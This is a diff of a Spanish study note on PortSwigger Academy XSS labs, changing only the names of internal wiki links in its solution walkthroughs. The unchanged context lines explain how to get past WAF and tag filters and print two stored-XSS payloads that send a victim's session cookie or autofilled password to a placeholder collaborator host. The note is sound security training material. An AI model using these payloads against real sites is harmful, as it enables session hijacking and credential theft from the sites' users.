@@ -187,7 +187,7 @@ Contexto sin codificar (reflejado, almacenado) → DOM por sink (document.write,
 ### Reflected XSS with most tags and attributes blocked
 
 > [!example]- Solución
-> **Aísla:** filtro de tags → [[XSS - bypass de filtros]]
+> **Aísla:** filtro de tags → [[XSS evasión - matriz de referencia]]
 >
 > 1. Un WAF bloquea casi todos los tags y atributos. Primero **enumero** qué pasa: Burp Intruder con la lista de tags, y sobre el que sobreviva, otra pasada con eventos.
 > 2. En este lab sobrevive `<body>` con el evento `onresize`.
@@ -199,7 +199,7 @@ Contexto sin codificar (reflejado, almacenado) → DOM por sink (document.write,
 ### Reflected XSS with all tags blocked except custom ones
 
 > [!example]- Solución
-> **Aísla:** [[XSS - bypass de filtros]]
+> **Aísla:** [[XSS evasión - matriz de referencia]]
 >
 > 1. Se bloquean todos los tags estándar, pero un **tag custom** (inventado) pasa.
 > 2. Le pongo `onfocus` + `autofocus`, y como `autofocus` solo no basta en algunos casos, disparo el foco por fragmento (`#x`) con `tabindex`.
@@ -211,7 +211,7 @@ Contexto sin codificar (reflejado, almacenado) → DOM por sink (document.write,
 ### Reflected XSS with some SVG markup allowed
 
 > [!example]- Solución
-> **Aísla:** [[XSS - bypass de filtros]]
+> **Aísla:** [[XSS evasión - matriz de referencia]]
 >
 > 1. El filtro deja pasar algo de SVG. Enumero (Intruder) qué tags SVG y qué atributos de evento sobreviven.
 > 2. Sobrevive `<animatetransform>` con `onbegin` (o `<image href onerror>`).
@@ -223,7 +223,7 @@ Contexto sin codificar (reflejado, almacenado) → DOM por sink (document.write,
 ### Reflected XSS in canonical link tag
 
 > [!example]- Solución
-> **Aísla:** [[XSS - bypass de filtros]]
+> **Aísla:** [[XSS evasión - matriz de referencia]]
 >
 > 1. El parámetro se refleja dentro de `<link rel="canonical" href="...">`. No hay contexto para tags ni eventos clásicos, pero puedo agregar atributos al `<link>`.
 > 2. Uso `accesskey` para registrar un atajo de teclado que dispare `onclick`.
@@ -313,7 +313,7 @@ Contexto sin codificar (reflejado, almacenado) → DOM por sink (document.write,
 ### Exploiting cross-site scripting to steal cookies
 
 > [!example]- Solución
-> **Aísla:** impacto, robo de sesión → [[XSS - a robo de sesión]]
+> **Aísla:** impacto, robo de sesión → [[Sesión - robo de token]]
 >
 > 1. Hay un XSS almacenado en los comentarios. Lo uso para exfiltrar la cookie de sesión de quien abra el post.
 > 2. **Payload** (en el comentario): `<script>fetch('https://COLLAB?c='+document.cookie)</script>`.
@@ -325,7 +325,7 @@ Contexto sin codificar (reflejado, almacenado) → DOM por sink (document.write,
 ### Exploiting cross-site scripting to capture passwords
 
 > [!example]- Solución
-> **Aísla:** [[XSS - a robo de sesión]]
+> **Aísla:** [[Sesión - robo de token]]
 >
 > 1. XSS almacenado. Aprovecho el **autocompletado** de contraseñas del navegador: si inyecto un formulario de login, el gestor rellena usuario y password.
 > 2. **Payload** (en el comentario): un `<input name=username>` + `<input type=password name=password onchange="fetch('https://COLLAB?creds='+btoa(this.value))">`.
@@ -347,8 +347,8 @@ Contexto sin codificar (reflejado, almacenado) → DOM por sink (document.write,
 
 ## Qué me llevo
 
-- [ ] Validar → [[XSS - reflejado]] · [[XSS - almacenado]] · [[XSS - DOM-based]] · [[XSS - CSP]] · [[XSS - dangling markup injection]] · [[XSS - bypass de filtros]] (`probado:` → fecha, `contexto: portswigger-academy`)
-- [ ] Payloads por contexto y por filtro → [[XSS payloads por contexto - matriz de referencia]]
+- [ ] Validar → [[XSS - reflejado]] · [[XSS - almacenado]] · [[XSS - DOM-based]] · [[XSS - CSP]] · [[XSS - dangling markup injection]] · [[XSS evasión - matriz de referencia]] (`probado:` → fecha, `contexto: portswigger-academy`)
+- [ ] Payloads por contexto y por filtro → [[XSS contextos - matriz de referencia]]
 
 ## Notas
 
